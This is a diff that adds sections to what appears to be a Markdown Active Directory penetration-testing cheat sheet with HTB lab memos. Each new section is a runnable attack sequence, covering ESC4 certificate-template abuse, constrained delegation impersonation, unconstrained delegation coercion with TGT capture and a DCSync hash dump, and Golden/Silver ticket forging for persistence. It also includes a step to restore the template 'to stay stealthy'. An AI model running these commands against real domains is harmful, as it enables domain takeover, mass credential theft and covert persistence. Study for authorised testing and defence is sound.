@@ -638,6 +638,27 @@ python3 CoerceAuthentication.py -u $USER -p $PASS -d $DOMAIN $TUN0 $DC_IP
 certipy auth -pfx dc_compromised.pfx -dc-ip $DC_IP
 ```
 
+#### 8.2.3 ESC4 Attack (Vulnerable Certificate Template Access Control)
+If you have write permissions (`GenericAll`/`WriteOwner`/`WriteDacl`) on a certificate template object:
+
+```bash
+# 1. Overwrite the template's configuration with one vulnerable to ESC1:
+#> With write access on the template, reconfigure it to be exploitable as ESC1 (a backup is saved automatically)
+certipy template -u $USER@$DOMAIN -p $PASS -dc-ip $DC_IP -template <VULN_TEMPLATE> -write-default-configuration
+
+# 2. Request a certificate impersonating the Domain Administrator (as in ESC1):
+#> With the template now vulnerable, request a certificate specifying the administrator's UPN
+certipy req -u $USER@$DOMAIN -p $PASS -dc-ip $DC_IP -target dc.$DOMAIN -ca <CA_NAME> -template <VULN_TEMPLATE> -upn administrator@$DOMAIN
+
+# 3. Authenticate with the obtained certificate:
+#> Same ending as ESC1: PKINIT gives you the Administrator's NTLM hash
+certipy auth -pfx administrator.pfx -dc-ip $DC_IP
+
+# 4. (Optional) Restore the template's original configuration to avoid leaving traces:
+#> Put the template back using the JSON backup saved in step 1, to stay stealthy
+certipy template -u $USER@$DOMAIN -p $PASS -dc-ip $DC_IP -template <VULN_TEMPLATE> -write-configuration <VULN_TEMPLATE>.json -no-save
+```
+
 ---
 
 ### 8.3 Resource-Based Constrained Delegation (RBCD)
@@ -664,6 +685,24 @@ impacket-wmiexec -k -no-pass target_dc.$DOMAIN
 
 > [!example]- 💡 Real HTB Memo: Support (BloodHound GenericAll & RBCD Attack)
 > On *Support*, BloodHound showed that user `armando`'s group held `GenericAll` permissions on the Domain Controller's `DC$` computer account. By creating a fake computer with `impacket-addcomputer` and setting up the delegation with `rbcd.py`, an impersonation TGS ticket for the Administrator was generated, achieving full control of the Domain Controller.
+
+#### 8.3.1 "Classic" Constrained Delegation (non Resource-Based)
+If BloodHound/`findDelegation.py` shows an account with `msDS-AllowedToDelegateTo` already set toward a specific SPN (no write access needed, it's a pre-existing delegation):
+
+```bash
+# 1. Enumerate accounts with constrained delegation already configured:
+#> Look for accounts that can already impersonate anyone toward a specific SPN: no write permission required
+impacket-findDelegation $DOMAIN/$USER:$PASS -dc-ip $DC_IP
+
+# 2. Request a service ticket impersonating the Administrator toward that SPN:
+#> With the credentials of the account holding the delegation, request a ticket as Administrator for the allowed service
+impacket-getST -spn <ALLOWED_SPN> -impersonate Administrator '$DOMAIN/<ACCOUNT_WITH_DELEGATION>:<PASSWORD>' -dc-ip $DC_IP
+
+# 3. Load the ticket and run commands against the target service:
+#> With the ticket in KRB5CCNAME, access the target service impersonating the Administrator
+export KRB5CCNAME=Administrator@<ALLOWED_SPN>.ccache
+impacket-wmiexec -k -no-pass <TARGET_FQDN>
+```
 
 ---
 
@@ -744,6 +783,49 @@ reg save hklm\system C:\Temp\system.save
 #> Extract every domain hash offline from NTDS.dit + SYSTEM: like a DCSync but starting from the files
 impacket-secretsdump -ntds C:\Temp\ntds.dit -system C:\Temp\system.save LOCAL
 ```
+
+---
+
+### 8.8 Unconstrained Delegation Abuse (Coercion + TGT Capture)
+If BloodHound shows a computer with the `TRUSTED_FOR_DELEGATION` flag (e.g. an application server, often the DC itself):
+
+```bash
+# 1. On Kali, start krbrelayx in listener mode to capture incoming TGTs:
+#> Stay listening: any machine with unconstrained delegation that authenticates to you hands over its full TGT
+python3 krbrelayx.py -dc-ip $DC_IP -ip $TUN0 -l /tmp/loot -f ccache
+
+# 2. Force the Domain Controller to authenticate to the host with unconstrained delegation (coercion):
+#> Force the DC to connect to the unconstrained-delegation host: its TGT will be intercepted by krbrelayx
+python3 CoerceAuthentication.py -u $USER -p $PASS -d $DOMAIN <UNCONSTRAINED_DELEGATION_HOST> $DC_IP
+
+# 3. Load the captured DC$ TGT and run DCSync:
+#> With the Domain Controller's TGT in hand, ask the DC itself for every domain hash: total compromise
+export KRB5CCNAME=/tmp/loot/<DC>.ccache
+impacket-secretsdump -k -no-pass $DOMAIN/'DC$'@dc.$DOMAIN -just-dc
+```
+
+---
+
+### 8.9 Golden & Silver Ticket Forging (Persistence with `ticketer.py`)
+With the NTLM hash of `krbtgt` (from a DCSync, see 8.7) or a service account's hash, you can forge valid Kerberos tickets without touching the DC again:
+
+```bash
+# Golden Ticket: valid TGT for any user/service in the domain, signed with the krbtgt hash:
+#> With the krbtgt hash, forge a TGT for any user (even a non-existent one): unlimited, persistent domain access
+impacket-ticketer -nthash <KRBTGT_NTHASH> -domain-sid <DOMAIN_SID> -domain $DOMAIN baduser
+
+# Silver Ticket: TGS valid only for a specific service, signed with that service account's hash:
+#> With the service account's NTLM hash, forge a ticket for just that service (e.g. cifs): stealthier, never touches the DC
+impacket-ticketer -nthash <SERVICE_ACCOUNT_NTHASH> -domain-sid <DOMAIN_SID> -domain $DOMAIN -spn cifs/target.$DOMAIN baduser
+
+# Load the forged ticket (saved as <user>.ccache) and run commands:
+#> The forged ticket is used like any other: load it into KRB5CCNAME and authenticate via Kerberos
+export KRB5CCNAME=baduser.ccache
+impacket-wmiexec -k -no-pass target.$DOMAIN
+```
+
+> [!info] Golden vs Silver
+> The Golden Ticket (signed with `krbtgt`) grants access to *any* service in the domain: it's the ultimate persistence but noisier. The Silver Ticket (signed with a single service account's hash) grants access only to that specific service, never touching the Domain Controller: stealthier, detectable only by monitoring that service account itself.
 
 ---
 
